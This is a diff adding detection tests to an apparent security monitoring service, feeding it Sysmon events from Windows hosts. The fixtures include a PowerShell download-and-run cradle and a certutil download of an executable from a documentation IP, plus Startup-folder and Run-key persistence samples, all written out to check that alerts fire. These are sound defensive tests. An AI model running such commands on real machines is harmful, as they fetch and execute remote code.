@@ -980,3 +980,102 @@ def test_wazuh_manager_key_can_run_the_connection_test(env):
     manager = add_device(env, "wazuh", "HQ Wazuh")
     response = env.client.post("/api/v1/ingest/test", headers={"X-SEER-API-Key": manager["api_key"]})
     assert response.json()["send_logs_to"] == "/api/v1/integrations/wazuh/alerts"
+
+
+def _sysmon(event_id, data, computer="WS-7"):
+    return {
+        "EventID": event_id,
+        "Channel": "Microsoft-Windows-Sysmon/Operational",
+        "Computer": computer,
+        "EventData": data,
+        "@timestamp": datetime.now(timezone.utc).isoformat(),
+    }
+
+
+def test_windows_malicious_powershell_and_lolbins_raise_alerts(env):
+    key = env.seer_key()
+
+    response = post_json(env, "windows", key, [
+        # A download-and-run PowerShell cradle.
+        _sysmon(1, {
+            "Image": r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            "CommandLine": "powershell -nop -w hidden IEX (New-Object Net.WebClient)"
+                           ".DownloadString('http://198.51.100.9/a.ps1')",
+            "ParentImage": r"C:\Windows\explorer.exe",
+            "User": "CORP\\bob",
+        }),
+        # certutil used as a downloader.
+        _sysmon(1, {
+            "Image": r"C:\Windows\System32\certutil.exe",
+            "CommandLine": "certutil -urlcache -f http://198.51.100.9/x.exe x.exe",
+            "ParentImage": r"C:\Windows\System32\cmd.exe",
+        }),
+        # A benign admin command must not alert.
+        _sysmon(1, {
+            "Image": r"C:\Windows\System32\cmd.exe",
+            "CommandLine": "ipconfig /all",
+            "ParentImage": r"C:\Windows\explorer.exe",
+        }),
+    ])
+
+    body = response.json()
+    assert body["stored"] == 3
+    rules = {
+        env.db.get(Alert, aid).title for aid in body["alerts_created"]
+    }
+    # Two malicious, one benign → two alerts.
+    assert len(body["alerts_created"]) == 2
+    assert any("download" in t.lower() for t in rules)
+    assert any("certutil" in t.lower() for t in rules)
+
+
+def test_windows_trojan_dropped_and_persistence_are_detected(env):
+    key = env.seer_key()
+
+    response = post_json(env, "windows", key, [
+        # A payload written into the Startup folder (persistence).
+        _sysmon(11, {
+            "Image": r"C:\Users\bob\AppData\Local\Temp\dropper.exe",
+            "TargetFilename": r"C:\Users\bob\AppData\Roaming\Microsoft\Windows"
+                              r"\Start Menu\Programs\Startup\update.vbs",
+        }),
+        # A Run key written into the registry (persistence).
+        _sysmon(13, {
+            "Image": r"C:\Users\bob\AppData\Local\Temp\dropper.exe",
+            "TargetObject": r"HKU\S-1-5-21\Software\Microsoft\Windows"
+                            r"\CurrentVersion\Run\Updater",
+            "Details": r"C:\Users\bob\AppData\Roaming\svc.exe",
+        }),
+        # A file disguised with a double extension.
+        _sysmon(11, {
+            "Image": r"C:\Windows\explorer.exe",
+            "TargetFilename": r"C:\Users\bob\Downloads\invoice.pdf.exe",
+        }),
+    ])
+
+    body = response.json()
+    assert body["stored"] == 3
+    assert len(body["alerts_created"]) == 3
+    titles = {env.db.get(Alert, aid).title.lower() for aid in body["alerts_created"]}
+    assert any("startup" in t for t in titles)
+    assert any("autorun" in t or "run" in t for t in titles)
+    assert any("double extension" in t for t in titles)
+
+
+def test_office_document_spawning_a_shell_is_flagged(env):
+    key = env.seer_key()
+
+    response = post_json(env, "windows", key, [
+        _sysmon(1, {
+            "Image": r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            "CommandLine": "powershell Get-Date",
+            "ParentImage": r"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE",
+            "User": "CORP\\bob",
+        }),
+    ])
+
+    body = response.json()
+    assert len(body["alerts_created"]) == 1
+    alert = env.db.get(Alert, body["alerts_created"][0])
+    assert alert.severity == 4
+    assert "launched" in alert.title.lower()
